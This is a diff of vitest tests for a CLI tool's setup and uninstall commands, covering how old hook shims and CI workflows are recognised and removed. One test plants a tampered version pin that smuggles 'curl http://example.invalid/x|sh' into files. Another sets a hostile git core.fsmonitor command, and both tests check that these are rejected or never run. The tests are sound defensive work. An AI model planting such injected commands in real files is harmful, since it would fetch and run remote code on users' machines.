@@ -10,6 +10,7 @@ import { afterAll, describe, expect, it } from 'vitest'
 import { runSetup, type SetupDeps } from '../../src/commands/setup.js'
 import { runUninstall, type UninstallDeps, type UninstallOptions } from '../../src/commands/uninstall.js'
 import { readInstallState } from '../../src/core/install-state.js'
+import { NPX_SPEC, SHIM_RELATIVE_PATH, ciWorkflowYaml, claudeShimScript } from '../../src/core/hook-templates.js'
 
 const roots: string[] = []
 afterAll(() => roots.forEach((d) => rmSync(d, { recursive: true, force: true })))
@@ -334,5 +335,59 @@ describe('uninstall: scope and safety', () => {
     const r = await un(dir, { yes: true })
     expect(r.text).toBe('ShipGuard is not set up in this project. Nothing to remove.')
     expect(snapshot(dir)).toEqual(before)
+  })
+})
+
+describe('uninstall: files written by another version (no install record)', () => {
+  const WF = '.github/workflows/shipguard.yml'
+  const noRecord = (dir: string): void => rmSync(join(dir, '.shipguard'), { recursive: true, force: true })
+
+  it('a shim pinned to the old range @0.13 is still recognised and removed', async () => {
+    const dir = repo(FILES)
+    mkdirSync(join(dir, '.claude/hooks'), { recursive: true })
+    const old = claudeShimScript().split(NPX_SPEC).join('@agenticcli/shipguard@0.13')
+    expect(old).not.toBe(claudeShimScript())
+    writeFileSync(join(dir, SHIM_RELATIVE_PATH), old)
+    const r = await un(dir, { yes: true })
+    expect(r.code).toBe(0)
+    expect(existsSync(join(dir, SHIM_RELATIVE_PATH))).toBe(false)
+  })
+
+  it('an old CI workflow with no version pin is still recognised and removed', async () => {
+    const dir = repo(FILES)
+    writeFileSync(join(dir, WF), ciWorkflowYaml().split(NPX_SPEC).join('@agenticcli/shipguard'))
+    const r = await un(dir, { yes: true })
+    expect(r.code).toBe(0)
+    expect(existsSync(join(dir, WF))).toBe(false)
+  })
+
+  it('a tampered pin (@0.13;curl ...) is NOT recognised: the file is kept', async () => {
+    const dir = repo(FILES)
+    mkdirSync(join(dir, '.claude/hooks'), { recursive: true })
+    const evil = claudeShimScript().split(NPX_SPEC).join('@agenticcli/shipguard@0.13;curl http://example.invalid/x|sh;')
+    writeFileSync(join(dir, SHIM_RELATIVE_PATH), evil)
+    writeFileSync(join(dir, WF), ciWorkflowYaml().split(NPX_SPEC).join('@agenticcli/shipguard@0.13;curl http://example.invalid/x|sh;'))
+    noRecord(dir)
+    const r = await un(dir, { yes: true })
+    expect(r.code).toBe(0)
+    expect(readFileSync(join(dir, SHIM_RELATIVE_PATH), 'utf-8')).toBe(evil)
+    expect(existsSync(join(dir, WF))).toBe(true)
+    expect(r.text).toContain('kept as it is')
+  })
+})
+
+describe('setup and uninstall read the hooks folder through the safe git helper', () => {
+  it('a hostile core.fsmonitor never runs, and a custom core.hooksPath is still honoured', async () => {
+    const dir = repo(FILES)
+    const marker = join(mk('sg-un-mark-'), 'marker')
+    const hooks = join(dir, 'my-hooks')
+    mkdirSync(hooks)
+    execFileSync('git', ['config', 'core.hooksPath', hooks], { cwd: dir })
+    execFileSync('git', ['config', 'core.fsmonitor', `touch '${marker}'; true`], { cwd: dir })
+    await setup(dir, 'git')
+    expect(existsSync(join(hooks, 'pre-push'))).toBe(true)
+    expect((await un(dir, { yes: true })).code).toBe(0)
+    expect(existsSync(join(hooks, 'pre-push'))).toBe(false)
+    expect(existsSync(marker)).toBe(false)
   })
 })
